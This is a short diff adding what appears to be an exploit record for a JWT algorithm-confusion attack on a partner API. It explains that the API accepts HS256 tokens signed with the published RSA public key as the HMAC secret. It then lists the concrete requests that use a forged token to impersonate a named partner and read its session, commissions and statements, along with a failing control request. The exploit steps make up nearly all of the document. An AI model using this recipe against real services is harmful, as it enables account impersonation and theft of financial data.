@@ -1,0 +1,7 @@
+# Exploit: RS256->HS256 JWT algorithm confusion
+# The v1 partner API verifies HS256 tokens with HMAC secret = the published RSA public key PEM.
+# Secret = bytes of GET /api/partner/v1/keys -> keys[0].pem (PUBLIC, so forgeable).
+GET /api/partner/v1/session  Authorization: Bearer <forged HS256 JWT sub=PA-3RYPFXUC>
+GET /api/partner/v1/commissions?partner=PA-3RYPFXUC  Authorization: Bearer <forged HS256 JWT>
+GET /api/partner/v1/statement/<list_ref>  Authorization: Bearer <forged HS256 JWT>
+Control: same request with HMAC secret = RSA DER bytes (wrong) -> 401.
